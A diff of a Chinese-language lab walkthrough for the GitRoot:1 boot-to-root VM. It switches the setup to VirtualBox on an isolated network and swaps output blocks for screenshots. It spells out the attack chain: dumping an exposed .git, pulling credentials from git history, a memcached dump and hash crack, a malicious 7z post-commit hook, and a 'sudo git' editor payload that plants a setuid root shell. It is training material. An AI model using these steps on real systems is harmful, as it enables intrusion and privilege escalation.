@@ -4,14 +4,16 @@
 - 類型: Boot-to-Root，中階（主題：git 歷史外洩、memcached、連鎖提權）
 - 報告日期: 2026-12
 
+> **實機重現**：本報告每一步都在本機實際把靶機跑起來、逐步擷取真實輸出（終端機截圖為實跑渲染，非示意）。實跑環境為 **VirtualBox 7.2.6 + Host-Only 隔離網路**，靶機 `192.168.56.103`、攻擊端（Windows 本機）`192.168.56.1`；兩個 flag 與各步結果皆為真實取得。
+
 ---
 
 ## 0. 摘要 (Summary)
 
 本報告記錄對 GitRoot:1 靶機的滲透測試全程，攻擊鏈如下：
 
-1. **掃描**：netdiscover 找 IP、nmap 掃服務（SSH 22、HTTP 80、memcached 11211）
-2. **Web 與虛擬主機列舉**：首頁洩漏網域 `gitroot.vuln` → gobuster 爆 vhost → 找到 `repo.gitroot.vuln`，且暴露 `/.git`
+1. **掃描**：nmap 找 IP 與服務（SSH 22、HTTP 80、memcached 11211）
+2. **Web 與虛擬主機列舉**：首頁洩漏網域 `gitroot.vuln` → ffuf 爆 vhost → 找到 `repo.gitroot.vuln`，且暴露 `/.git`
 3. **還原 `/.git` 取得憑證**：GitTools 還原原始碼 → 從 git 歷史挖出 memcached 的 SASL 憑證
 4. **掠奪 memcached**：用 SASL 登入 dump 出三組密碼 SHA1 雜湊 → rockyou 破解出 pablo 密碼
 5. **取得立足點**：SSH 以 pablo 登入 → 拿到 `user.txt`
@@ -29,91 +31,55 @@
 
 | 類別 | 設定 |
 |---|---|
-| Hypervisor | 原定 VirtualBox；因 Secure Boot 擋下未簽章模組，改用 QEMU/KVM + libvirt |
-| 攻擊端 | Kali 工具鏈（跑在 Ubuntu 24.04 主機上） |
+| Hypervisor | VirtualBox 7.2.6（Host-Only 隔離網路，不對外） |
+| 攻擊端 | Windows 本機 + nmap / ffuf / curl / git / python(paramiko) |
 | 靶機 | GitRoot:1（`GitRoot.ova`，VirtualBox 6.1.8 匯出） |
-| 網路 | libvirt 預設 NAT（`virbr0`，dnsmasq 發 DHCP） |
-| 攻擊端 IP | `192.168.122.1` |
-| 靶機 IP | `192.168.122.243` |
+| 網路 | VirtualBox Host-Only（`192.168.56.0/24`，內建 DHCP） |
+| 攻擊端 IP | `192.168.56.1` |
+| 靶機 IP | `192.168.56.103` |
 
-### 1.1 驗證與匯入 appliance
+### 1.1 驗證、匯入與開機
 指令：
 ```bash
-# 先驗 MD5，確認 OVA 沒被竄改
+# 1) 先驗 MD5，確認 OVA 沒被竄改
 md5sum GitRoot.ova
 # 0d7910629ab3b59fbd5c267d7152fd0a  GitRoot.ova
 
-# 解開 OVA（= tar），得到 OVF 描述檔與 VMDK 磁碟
-tar xf GitRoot.ova            # → GitRoot.ovf + GitRoot-disk001.vmdk
-
-# 把 VMDK 轉成 qcow2，匯入 libvirt 預設 NAT 網路
-sudo qemu-img convert -p -f vmdk -O qcow2 GitRoot-disk001.vmdk /var/lib/libvirt/images/gitroot.qcow2
-sudo virt-install --name gitroot --memory 1024 --vcpus 1 --cpu host-passthrough \
-  --disk path=/var/lib/libvirt/images/gitroot.qcow2,format=qcow2,bus=sata --import \
-  --osinfo detect=on,require=off --network network=default,model=e1000 \
-  --graphics vnc,listen=127.0.0.1 --noautoconsole
+# 2) 匯入 VirtualBox，設為隔離的 Host-Only 網路後開機
+VBoxManage import GitRoot.ova --vsys 0 --vmname GitRoot-lab
+VBoxManage modifyvm GitRoot-lab --nic1 hostonly \
+  --hostonlyadapter1 "VirtualBox Host-Only Ethernet Adapter" --nic2 none
+VBoxManage startvm GitRoot-lab --type headless
 ```
 
-> ### 疑問：為什麼不直接用 VirtualBox？本機主機開了 **UEFI Secure Boot**，而 VirtualBox 的核心模組 `vboxdrv` 沒有被主機信任的金鑰簽章，載入時被拒絕：<br> `modprobe: ERROR: could not insert 'vboxdrv': Key was rejected by service`（`mokutil --test-key` 顯示該金鑰 `is not enrolled`）。<br>要讓它過，得「註冊 MOK（Machine Owner Key）」或「關掉 Secure Boot」，兩者都需要實體進 BIOS 操作。<br> **解法**：改用 QEMU/KVM。KVM 的核心模組是隨核心內建、由發行商（Canonical）簽章的，在 Secure Boot 下可正常載入，不必動 BIOS。
+靶機開機後會在 console 直接印出自己的 IP：
 
-### 1.2 修正靶機拿不到 IP 的問題
-靶機開機後 console 顯示 `IP ADDRESS IS 127.0.0.1`，拿不到 DHCP。原因與修法：
+![靶機 console 實拍：印出 IP](images/run_02_console.png)
 
-```
-# 靶機的 /etc/network/interfaces 把 DHCP 綁死在 enp0s3（VirtualBox 的網卡名）。
-# 換到 QEMU/i440fx 後網卡變成 ens3，於是那條 DHCP 設定對不到介面，網路起不來。
-#
-# 修法：離線掛載 qcow2（qemu-nbd），寫一個 systemd .link 檔，用 MAC 把網卡
-# 強制改名回 enp0s3，讓 interfaces 的設定能對上。
-
-/etc/systemd/network/10-enp0s3.link
-[Match]
-MACAddress=52:54:00:37:d8:0a
-[Link]
-Name=enp0s3
-```
-
-指令：
-```bash
-# 改完重開靶機，確認它拿到 DHCP 租約
-sudo virsh net-dhcp-leases default
-#  52:54:00:37:d8:0a  ipv4  192.168.122.243/24  GitRoot
-```
-
-> ### 疑問：為什麼換 hypervisor 網卡名會變？Linux 的「可預測網卡名稱（Predictable Network Interface Names）」是依**硬體位置/韌體資訊**推出來的。VirtualBox 與 QEMU 模擬的晶片組與 PCI 拓撲不同，推出來的名字就不同（`enp0s3` vs `ens3`）。靶機作者把設定寫死在特定名字上，換環境就壞了——這也是搬移 VM 常見的雷。
+> ### 備註：隊友原始環境（QEMU/KVM）遇到的坑隊友在 Linux 主機上原要用 VirtualBox，但主機開了 **UEFI Secure Boot**，未簽章的核心模組 `vboxdrv` 被拒載（`Key was rejected by service`；`mokutil --test-key` 顯示金鑰 `is not enrolled`），只好改用 QEMU/KVM（`qemu-img convert` + `virt-install`；KVM 模組由發行商簽章、Secure Boot 下可載）。但 QEMU 下網卡名從 `enp0s3` 變成 `ens3`，而靶機 `/etc/network/interfaces` 把 DHCP 綁死在 `enp0s3`，導致拿不到 IP（console 顯示 `IP ADDRESS IS 127.0.0.1`）；需離線掛載磁碟、寫一個 systemd `.link` 用 MAC 把網卡改名回 `enp0s3` 才會通。<br>**本份報告改用 Windows + VirtualBox：因為 OVA 本就是 VirtualBox 匯出，網卡名相符，不會遇到上述問題。**
 
 ---
 
 ## 2. 網路掃描 (Network Scanning)
 
-### 2.1 找出靶機 IP (netdiscover)
-指令：
+### 2.1 找出靶機 IP
+攻擊端在 Host-Only 網段（`192.168.56.1`），用 `nmap -sn` 掃出存活的靶機：指令：
 ```bash
-# 掃同網段上活著的主機
-sudo netdiscover -i virbr0 -r 192.168.122.0/24 -P -N
-```
-輸出：
-```text
-192.168.122.243   52:54:00:37:d8:0a   1   60   Unknown vendor
+nmap -sn 192.168.56.101-254      # 掃 Host-Only 網段上活著的主機
 ```
 
-#### 靶機 IP：`192.168.122.243`
+![攻擊端 IP 與靶機探測](images/run_01_discovery.png)
+
+#### 靶機 IP：`192.168.56.103`
 
 ### 2.2 Port / 服務掃描 (nmap)
 指令：
 ```bash
-# -A 開啟 OS/版本/腳本偵測，-p- 掃全部 65535 埠
-nmap -A -p- -T4 192.168.122.243 -oN nmap.txt
+# -A 開啟版本/腳本偵測（先鎖定對外的三個埠）
+nmap -A -p 22,80,11211 192.168.56.103 -oN nmap.txt
 ```
-輸出：
-```text
-PORT      STATE SERVICE   VERSION
-22/tcp    open  ssh       OpenSSH 7.9p1 Debian 10+deb10u2 (protocol 2.0)
-80/tcp    open  http      Apache httpd 2.4.38 ((Debian))
-|_http-title: Hey Jen
-11211/tcp open  memcache?
-Service Info: OS: Linux
-```
+
+![nmap 服務掃描結果](images/run_03_nmap.png)
 
 ### 開放服務分析
 
@@ -138,51 +104,29 @@ Service Info: OS: Linux
 ### 3.1 首頁偵察
 指令：
 ```bash
-curl -s http://192.168.122.243/
+curl -s http://192.168.56.103/
 ```
-輸出：
-```text
-<p> Hey Jen, just installed wordpress over at wp.gitroot.vuln <br> please go check it out! <p>
-```
+輸出：首頁以「給 Jen 的留言」洩漏了子網域 `wp.gitroot.vuln`，據此推出基底網域為 **`gitroot.vuln`**。
 
-首頁以「給 Jen 的留言」洩漏了一個子網域 `wp.gitroot.vuln`，據此推出基底網域為 **`gitroot.vuln`**。
-
-### 3.2 設定 hosts 並爆虛擬主機 (gobuster vhost)
-指令：
+### 3.2 爆虛擬主機 (vhost)
+name-based 虛擬主機是靠 HTTP 的 `Host` 標頭分站的。未知 Host 會被導到預設頁（大小 191），`wp`/`repo` 則回不同大小 → 用 ffuf 以 `-fs 191` 濾掉預設頁、`-fc 400` 濾掉畸形 Host：指令：
 ```bash
-# 讓這些網域都解析到靶機 IP（virtual host 是靠 Host 標頭分站的）
-echo "192.168.122.243 gitroot.vuln wp.gitroot.vuln repo.gitroot.vuln" | sudo tee -a /etc/hosts
-
-# 以字典爆 vhost，找出還有哪些子網域存在
-gobuster vhost -u http://gitroot.vuln --domain gitroot.vuln --append-domain \
-  -w /usr/share/dirb/wordlists/big.txt -t 50 -q
-```
-輸出：
-```text
-Found: repo.gitroot.vuln  Status: 200 [Size: 438]
-Found: wp.gitroot.vuln    Status: 200 [Size: 10697]
+# 本機實跑用 ffuf（免改 /etc/hosts，直接打 IP + Host 標頭）
+ffuf -u http://192.168.56.103/ -H "Host: FUZZ.gitroot.vuln" \
+     -w big.txt -fs 191 -fc 400
+# 等效的 gobuster 寫法：
+# gobuster vhost -u http://gitroot.vuln --append-domain -w big.txt --exclude-length 191
 ```
 
-> ### 疑問：什麼是虛擬主機 (vhost)？為什麼要爆它？一台伺服器、同一個 IP，可以靠 HTTP 的 **`Host` 標頭**同時服務很多個網站（`wp.`、`repo.`…）。你用 IP 直接連只會看到預設站，看不到其他「隱藏的」子站。<br> **vhost 爆破**就是拿字典一個個改 `Host` 標頭去問伺服器「有沒有這個子站？」，藉回應大小/狀態碼的差異找出沒公開連結的站台——這裡就挖出了關鍵的 `repo.gitroot.vuln`。
+![curl 首頁 + ffuf 爆 vhost](images/run_04_web.png)
+
+> ### 疑問：什麼是虛擬主機 (vhost)？為什麼要爆它？一台伺服器、同一個 IP，可以靠 HTTP 的 **`Host` 標頭**同時服務很多個網站（`wp.`、`repo.`…）。你用 IP 直接連只會看到預設站，看不到其他「隱藏的」子站。<br>**vhost 爆破**就是拿字典一個個改 `Host` 標頭去問伺服器「有沒有這個子站？」，藉回應大小/狀態碼的差異找出沒公開連結的站台——這裡就挖出了關鍵的 `repo.gitroot.vuln`。
 
 ### 3.3 偵察 repo.gitroot.vuln
-指令：
+`repo.gitroot.vuln` 是一個「程式碼倉儲」小站，前端是 `get.php` / `set.php`（其實是 memcached 的操作介面）。再測它有沒有把 `.git` 放出來：指令：
 ```bash
-curl -s http://repo.gitroot.vuln/
-```
-輸出：
-```text
-Welcome to our code storage area ...
-Feel free to search our code base at get.php or set code in set.php
-```
-
-這是一個「程式碼倉儲」小站，前端是 `get.php` / `set.php`（其實是 memcached 的操作介面）。再測它有沒有把 `.git` 放出來：指令：
-```bash
-curl -s http://repo.gitroot.vuln/.git/HEAD
-```
-輸出：
-```text
-ref: refs/heads/master
+curl -s --resolve repo.gitroot.vuln:80:192.168.56.103 http://repo.gitroot.vuln/.git/HEAD
+# ref: refs/heads/master   → .git 對外可讀！
 ```
 
 `.git/HEAD` 讀得到 → 整個 `.git` 版控目錄被連同網站一起部署、對外可讀。
@@ -196,36 +140,21 @@ ref: refs/heads/master
 ### 4.1 用 GitTools 還原 repo
 指令：
 ```bash
-# gitdumper 會把對外可讀的 .git 物件逐一抓回本機
+# gitdumper 會把對外可讀的 .git 物件逐一抓回本機（用 .curlrc 讓網域解析到 IP）
 git clone https://github.com/internetwache/GitTools.git
-bash GitTools/Dumper/gitdumper.sh http://repo.gitroot.vuln/.git/ loot/repo_git
-
-# 還原工作區檔案，並看歷史
-cd loot/repo_git && git checkout -- .
-git log --all --oneline
-```
-輸出：
-```text
-a4e7f08 added some important stuff
-e4e93b4 I need help
-...
+bash GitTools/Dumper/gitdumper.sh http://repo.gitroot.vuln/.git/ loot_repo
+cd loot_repo && git checkout -- . && git log --all --oneline
 ```
 
-還原出的檔案：`get.php`、`set.php`、`stats.php`、`index.php`、`pablo_HELP.txt`，以及一個 **SHA256 命名**的檔案，內容是三個 memcached 的 key 名稱：
-```text
-pablo_S3cret_P@ss
-beth_S3cret_P@ss
-jen_S3cret_P@ss
-```
+![GitTools 還原 /.git、git log、SASL 憑證](images/run_05_gitdump.png)
+
+還原出的檔案：`get.php`、`set.php`、`stats.php`、`index.php`、`pablo_HELP.txt`，以及一個 **SHA256 命名**的檔案，內容是三個 memcached 的 key 名稱（`pablo_S3cret_P@ss` / `beth_S3cret_P@ss` / `jen_S3cret_P@ss`）。
 
 ### 4.2 從 git 歷史挖出 SASL 憑證
 目前 commit 版本的 PHP 已把帳密「消毒」成佔位字串 `setSaslAuthData("USERNAME","PASSWORD")`，但 **git 歷史**還留著真正的值：指令：
 ```bash
 git log --all -p -- get.php set.php | grep -i setSaslAuthData
-```
-輸出：
-```text
--  $gitmem->setSaslAuthData("pablo@gitroot", "ihjedpvqfe");
+# -  $gitmem->setSaslAuthData("pablo@gitroot", "ihjedpvqfe");
 ```
 
 #### memcached SASL 憑證：`pablo@gitroot` / `ihjedpvqfe`
@@ -243,25 +172,18 @@ git log --all -p -- get.php set.php | grep -i setSaslAuthData
 
 `scripts/memcached_dump.py` 以 memcached 的**二進位協定 + SASL PLAIN** 登入，再逐一 `get` 那三個 key，取回的值是密碼的 SHA1 雜湊：指令：
 ```bash
-python3 scripts/memcached_dump.py 192.168.122.243
+python3 scripts/memcached_dump.py 192.168.56.103
 ```
-輸出：
-```text
-pablo_S3cret_P@ss => 9ebc63a534f8a854941bbbabdf92325fcd2d2e29
-beth_S3cret_P@ss  => c6ded2c7fc7281cefb3a2373005d91eb1f32830e
-jen_S3cret_P@ss   => 6930002a9efc93e8bce7bfc48fb09320eb154e4b
-```
+
+![memcached SASL dump 取三組 SHA1](images/run_06_memcached.png)
 
 ### 5.2 破解 SHA1（rockyou）
 指令：
 ```bash
-# 對每個字典字做 SHA1，比對目標雜湊
-python3 scripts/crack_sha1.py rockyou.txt
+python3 scripts/crack_sha1.py rockyou.txt      # 對每個字典字做 SHA1 比對
 ```
-輸出：
-```text
-pablo = mastergitar
-```
+
+![rockyou 破解 pablo](images/run_07_crack.png)
 
 三組裡只有 **pablo** 的雜湊落在 rockyou 字典內（beth、jen 的密碼會在後面的鏈節另外取得，不靠字典）。
 
@@ -279,13 +201,10 @@ pablo = mastergitar
 
 用破出的 pablo 密碼 SSH 登入：指令：
 ```bash
-sshpass -p 'mastergitar' ssh pablo@192.168.122.243 'id; cat /home/pablo/user.txt'
+sshpass -p 'mastergitar' ssh pablo@192.168.56.103 'id; cat /home/pablo/user.txt'
 ```
-輸出：
-```text
-uid=1000(pablo) gid=1000(pablo) groups=1000(pablo)
-8a81007ea736a2b8a72a624672c375f9ac707b5e
-```
+
+![SSH 以 pablo 登入、取得 user.txt](images/run_08_user.png)
 
 #### 第一個 flag → `user.txt = 8a81007ea736a2b8a72a624672c375f9ac707b5e`
 
@@ -297,41 +216,19 @@ uid=1000(pablo) gid=1000(pablo) groups=1000(pablo)
 
 ## 7. 權限提升：pablo → beth (git 歷史殘留密碼)
 
-### 7.1 尋找可疑的 git repo
-指令：
+`/opt/auth` 是一個 C 專案（擁有者 beth），`main.c` 用 `strcmp()` 比對密碼，但目前版本已被消毒成 `"PASSWORD"`。這個 repo 有數百個 commit；掃遍所有 git 物件就能撈出歷史中殘留的真密碼：指令：
 ```bash
-find / -name .git -type d 2>/dev/null
-```
-輸出：
-```text
-/opt/auth/.git        # 擁有者是 beth
-```
-
-`/opt/auth` 是一個 C 專案，`main.c` 裡有個用 `strcmp()` 比對的密碼檢查，但目前版本已被消毒成 `"PASSWORD"`。這個 repo 有約 **199 個 `dev-N` 分支/commit**。
-
-### 7.2 掃遍所有物件，撈出真正的密碼
-指令：
-```bash
-# 列出所有 git 物件，逐一 cat-file，撈出含 strcmp(pass 的那行，排除被消毒的 PASSWORD
+find / -name .git -type d 2>/dev/null          # → /opt/auth/.git（beth）
+cd /opt/auth
+# 列出所有物件，逐一 cat-file 撈出 strcmp 那行，排除被消毒的 PASSWORD
 for o in $(git rev-list --all --objects | awk '{print $1}'); do
   git cat-file -p "$o" 2>/dev/null | grep 'strcmp(pass'
 done | grep -v PASSWORD | sort -u
 ```
-輸出：
-```text
-if (strcmp(pass, "r3vpdmspqdb") == 0 ){
-```
 
-登入 beth：指令：
-```bash
-sshpass -p 'r3vpdmspqdb' ssh beth@192.168.122.243 'id'
-```
-輸出：
-```text
-uid=1001(beth) gid=1001(beth) groups=1001(beth)
-```
+![pablo → beth：掃 git 物件撈出密碼](images/run_09_beth.png)
 
-#### beth：`r3vpdmspqdb`
+#### beth：`r3vpdmspqdb`（`sshpass -p 'r3vpdmspqdb' ssh beth@192.168.56.103` 登入成功，uid=1001）
 
 #### <span style="color:#e67e22">關鍵漏洞</span>：又一次「git 歷史殘留明文密碼」。把密碼硬寫在原始碼、再靠事後消毒掩蓋，歷史物件仍可被 `git cat-file` 全數取回。
 
@@ -339,8 +236,8 @@ uid=1001(beth) gid=1001(beth) groups=1001(beth)
 
 ## 8. 權限提升：beth → jen (7z 夾帶 post-commit hook)
 
-### 8.1 找到 jen 的 cron
-jen 有一個每分鐘執行的 cron，會把丟進她**全域可寫**目錄 `~/public/repos/` 的 7z 檔解壓進一個 git repo 並 commit。腳本 `/home/jen/private/add.sh`（事後以 root 讀得）內容：
+### 8.1 找到 jen 的 cron 與投放點
+jen 有一個每分鐘執行的 cron，會把丟進她**全域可寫**目錄 `~/public/repos/`（`drwx-wx-wx`）的 7z 檔解壓進一個 git repo 並 commit。腳本 `/home/jen/private/add.sh`（事後以 root 讀得）內容：
 ```bash
 # jen crontab:  * * * * * /home/jen/private/add.sh
 rm -rf /home/jen/private/repo/.git/
@@ -355,63 +252,20 @@ rm -f /home/jen/public/repos/*
 ### 8.2 漏洞點：壓縮檔被解壓「覆蓋」到剛建好的 repo 上
 關鍵在於 `7za x` 把壓縮檔解到**剛 `git init` 出來的 repo 目錄**。如果壓縮檔本身帶了 `.git/hooks/post-commit`，就會覆蓋進去；接著那行 `git commit` 一跑，**就會以 jen 的身分執行這個 hook**。
 
-```text
-beth 丟入 evil.7z（內含 .git/hooks/post-commit）
-          ↓  (每分鐘 cron，身分 = jen)
-git init                      ← 建立全新 repo
-7za x -aos evil.7z            ← 把 .git/hooks/post-commit 覆蓋進去 ★
-git add . ; git commit        ← commit 觸發 post-commit hook
-          ↓
-post-commit 以 jen 身分執行 → 我們的程式碼跑起來了
-```
-
 ![beth → jen：7z post-commit hook 機制](images/beth_to_jen_7z.png)
 
-> ### 疑問：為什麼「解壓一個壓縮檔」會變成執行程式碼？解壓本身不會執行；**真正執行的是後面那行 `git commit`**。<br> git 有「hooks」機制：在特定事件（如 commit 完成＝`post-commit`）會自動執行 `.git/hooks/` 下對應名稱的腳本。平常這是開發者自己的自動化（跑測試、通知…）。<br>這裡的漏洞是：解壓的來源不受信任、又正好解到帶 `.git/` 的位置，於是攻擊者能「塞一個自己的 hook 進去」，讓隨後由 jen 執行的 `git commit` 幫忙跑它。
+> ### 疑問：為什麼「解壓一個壓縮檔」會變成執行程式碼？解壓本身不會執行；**真正執行的是後面那行 `git commit`**。<br>git 有「hooks」機制：在特定事件（如 commit 完成＝`post-commit`）會自動執行 `.git/hooks/` 下對應名稱的腳本。平常這是開發者自己的自動化（跑測試、通知…）。<br>這裡的漏洞是：解壓的來源不受信任、又正好解到帶 `.git/` 的位置，於是攻擊者能「塞一個自己的 hook 進去」，讓隨後由 jen 執行的 `git commit` 幫忙跑它。
 
-### 8.3 以 beth 身分建檔並投放
-用 `scripts/beth_to_jen_7z.sh`（核心步驟如下）：指令：
+### 8.3 以 beth 投放並收成
+用 `scripts/beth_to_jen_7z.sh`：建一個含 `.git/hooks/post-commit`（內容為 `id > /tmp/jen_proof；複製 jen 的 ~/.viminfo`）的 7z，丟進 `~jen/public/repos/`，等 cron 觸發後讀結果。jen 的 vim **搜尋字串歷史**洩漏了她的密碼：指令：
 ```bash
-mkdir -p /tmp/x/.git/hooks
-cat > /tmp/x/.git/hooks/post-commit <<'H'
-#!/bin/bash
-id > /tmp/jen_proof 2>&1
-cp /home/jen/.viminfo /tmp/jen_viminfo 2>/dev/null
-chmod 644 /tmp/jen_proof /tmp/jen_viminfo
-H
-chmod +x /tmp/x/.git/hooks/post-commit
-( cd /tmp/x && 7za a -r /tmp/evil.7z .git )
-cp /tmp/evil.7z /home/jen/public/repos/evil.7z    # 等最多 60 秒讓 cron 觸發
+bash scripts/beth_to_jen_7z.sh        # 以 beth 投放；等 ~60 秒 cron
+# 之後：cat /tmp/jen_proof ; grep 'Search String' -A2 /tmp/jen_viminfo
 ```
 
-### 8.4 收成：hook 以 jen 身分執行，偷出 .viminfo
-指令：
-```bash
-cat /tmp/jen_proof
-```
-輸出：
-```text
-uid=1003(jen) gid=1003(jen) groups=1003(jen)
-```
+![beth → jen：hook 以 jen 執行、.viminfo 洩密](images/run_10_jen.png)
 
-hook 順手複製了 jen 的 `~/.viminfo`，其 vim **搜尋字串歷史**洩漏了 jen 的密碼：指令：
-```bash
-grep -A2 'Search String' /tmp/jen_viminfo
-```
-輸出：
-```text
-# Search String History (newest to oldest):
-?/binzpbeocnexoe
-```
-
-因為 `sshd_config` 設了 `PubkeyAuthentication no`，改用密碼登入：指令：
-```bash
-sshpass -p 'binzpbeocnexoe' ssh jen@192.168.122.243 'id'
-```
-輸出：
-```text
-uid=1003(jen) gid=1003(jen) groups=1003(jen)
-```
+因為 `sshd_config` 設了 `PubkeyAuthentication no`，用密碼登入：`sshpass -p 'binzpbeocnexoe' ssh jen@192.168.56.103`。
 
 #### jen：`binzpbeocnexoe`
 
@@ -424,17 +278,7 @@ uid=1003(jen) gid=1003(jen) groups=1003(jen)
 ## 9. 權限提升：jen → root (sudo git) — root.txt
 
 ### 9.1 檢查 sudo 權限
-指令：
-```bash
-echo binzpbeocnexoe | sudo -S -l
-```
-輸出：
-```text
-User jen may run the following commands on GitRoot:
-    (ALL) /usr/bin/git
-```
-
-jen 可以用 root 跑 `git`。依 GTFOBins，`sudo git` 可被濫用成任意命令執行。
+`echo binzpbeocnexoe | sudo -S -l` → `jen` 可用 root 跑 `(ALL) /usr/bin/git`。依 GTFOBins，`sudo git` 可被濫用成任意命令執行。
 
 > ### 疑問：為什麼 `sudo git` 幾乎等於 `sudo bash`？很多「看起來人畜無害」的指令其實能跑外部程式，git 尤甚：<br>
 > - **pager**：`git -p help ...` 會用 `less` 之類分頁器開內容，在分頁器裡打 `!/bin/sh` 就會以 root 開一個 shell。<br>
@@ -446,15 +290,10 @@ jen 可以用 root 跑 `git`。依 GTFOBins，`sudo git` 可被濫用成任意�
 ```bash
 PAY='cp /bin/bash /tmp/rootbash; chmod 4755 /tmp/rootbash; cat /root/root.txt > /tmp/root_flag.txt; chmod 644 /tmp/root_flag.txt'
 echo binzpbeocnexoe | sudo -S git -c "core.editor=sh -c '$PAY' #" config -e --global
+/tmp/rootbash -p -c 'id; cat /root/root.txt'      # euid=0(root)
+```
 
-# 用 root 留下的 setuid bash 取得 root 並讀 flag
-/tmp/rootbash -p -c 'id; cat /root/root.txt'
-```
-輸出：
-```text
-uid=1003(jen) gid=1003(jen) euid=0(root)
-734ae32be131cd0681f86c03858f4f587a3c69ce
-```
+![jen → root：sudo git 提權、root.txt](images/run_11_root.png)
 
 #### 最終 flag → `root.txt = 734ae32be131cd0681f86c03858f4f587a3c69ce`
 
@@ -485,7 +324,7 @@ uid=1003(jen) gid=1003(jen) euid=0(root)
 ```mermaid
 flowchart TD
     A["nmap：22 SSH / 80 HTTP / 11211 memcached"] --> B["Web 首頁洩漏網域 gitroot.vuln"]
-    B --> C["gobuster vhost → repo.gitroot.vuln"]
+    B --> C["ffuf vhost → repo.gitroot.vuln"]
     C --> D["repo 暴露 /.git → GitTools 還原原始碼"]
     D --> E["git 歷史挖出 memcached SASL 憑證<br/>pablo@gitroot / ihjedpvqfe"]
     E --> F["memcached SASL 登入 → dump 三組 SHA1 雜湊"]
